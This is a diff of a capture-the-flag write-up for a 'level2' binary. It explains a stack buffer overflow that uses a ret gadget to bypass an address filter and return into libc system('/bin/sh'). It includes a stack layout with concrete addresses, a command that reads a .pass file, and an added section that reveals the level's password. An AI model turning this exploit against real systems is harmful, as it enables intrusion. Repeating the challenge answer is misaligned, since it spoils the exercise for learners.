@@ -1,14 +1,10 @@
-# Level2 – Step-by-Step Exploit Guide
-
-# Introduction
+# Intro
 
 This guide describes the process used to exploit a buffer overflow vulnerability in the `level2` executable. The procedure relies on Return-Oriented Programming (ROP) techniques to bypass a custom security filter and redirect execution flow into `libc`.
 
 The objective is to execute `system("/bin/sh")` and obtain shell access.
 
----
-
-# Exploit Overview
+# Exploit
 
 The `level2` challenge is solved through a stack-based buffer overflow combined with a Return-Oriented Programming (ROP) bypass.
 
@@ -36,7 +32,7 @@ A ROP gadget is used to bypass the binary's address validation filter.
 
 ---
 
-# Step-by-Step Exploitation
+# Step-by-Step
 
 ## Step 0 – Determine the Buffer Offset
 
@@ -148,7 +144,7 @@ Payload structure:
 
 ## Step 7 – Execute the Exploit Payload
 
-The payload may be generated using Python and piped into the executable.
+The payload may be generated using Python and piped into the executable. The payload overflows a Stack.
 
 Example command:
 
@@ -163,7 +159,7 @@ sys.stdout.write(payload)'; cat) | ./level2
 
 ---
 
-## Payload Breakdown
+### Payload Breakdown
 
 | Component | Purpose |
 |---|---|
@@ -174,6 +170,27 @@ sys.stdout.write(payload)'; cat) | ./level2
 | `"/bin/sh"` pointer | Argument passed to `system()` |
 
 ---
+
+### Stack Layout Before Overflow
+
+```text
+| Buffer              |
+| Saved EBP           |
+| Saved Return Address|
+```
+
+---
+
+### Stack Layout After Overflow
+
+```text
+| AAAAAAAAAAAAAAAA... |
+| Overwritten EBP     |
+| 0x0804853e          |
+| 0xb7e6b060          |
+| JUNK                |
+| 0xb7f8cc58          |
+```
 
 ## Step 8 – Retrieve the Password
 
@@ -187,42 +204,6 @@ Example command:
 cat /home/user/.pass
 ```
 
-The password should then be recorded for use in the next level.
-
----
-
-# Technical Explanation
-
-## Stack Layout Before Overflow
-
-```text
-| Buffer              |
-| Saved EBP           |
-| Saved Return Address|
-```
-
----
-
-## Stack Layout After Overflow
-
-```text
-| AAAAAAAAAAAAAAAA... |
-| Overwritten EBP     |
-| 0x0804853e          |
-| 0xb7e6b060          |
-| JUNK                |
-| 0xb7f8cc58          |
-```
-
-After the vulnerable function returns:
-
-1. Execution jumps to the `ret` gadget.
-2. The `ret` instruction pops the next stack value into EIP.
-3. Execution continues at `system()`.
-4. `system("/bin/sh")` executes.
-
----
-
 # Why the Exploit Works
 
 The exploit succeeds because:
@@ -235,47 +216,10 @@ The exploit succeeds because:
 
 The protection mechanism fails because it does not account for chained execution through ROP instructions.
 
----
+# Pass
 
-# Security Weaknesses
+```text
+492deb0e7d14c4b5695173cca843c4384fe52d0857c2b0718e1a521a4d33ec02 
+```
 
-The executable demonstrates several common security weaknesses:
 
-| Weakness | Impact |
-|---|---|
-| Stack buffer overflow | Enables EIP overwrite |
-| Incomplete address filtering | Allows indirect libc execution |
-| No stack canaries | Stack corruption remains undetected |
-| No ASLR | Predictable memory addresses |
-| No PIE | Static executable addresses |
-
----
-
-# Exploit Classification
-
-| Category | Classification |
-|---|---|
-| Exploit Type | Stack Buffer Overflow |
-| Technique | Return-Oriented Programming |
-| Method | ROP Filter Bypass |
-| Target | Saved Return Address |
-| Architecture | ELF32 i386 |
-| Memory Corruption | Yes |
-| Shell Spawn | Yes |
-
----
-
-# Conclusion
-
-This challenge demonstrates how incomplete security mechanisms can be bypassed using Return-Oriented Programming techniques.
-
-By:
-
-- overflowing the stack
-- overwriting the saved Return Address
-- redirecting execution through a trusted `ret` instruction
-- chaining execution into `system("/bin/sh")`
-
-the custom address validation filter is successfully bypassed.
-
-This exploit highlights how attackers can abuse legitimate instructions already present inside executable code to circumvent security checks and gain arbitrary code execution.
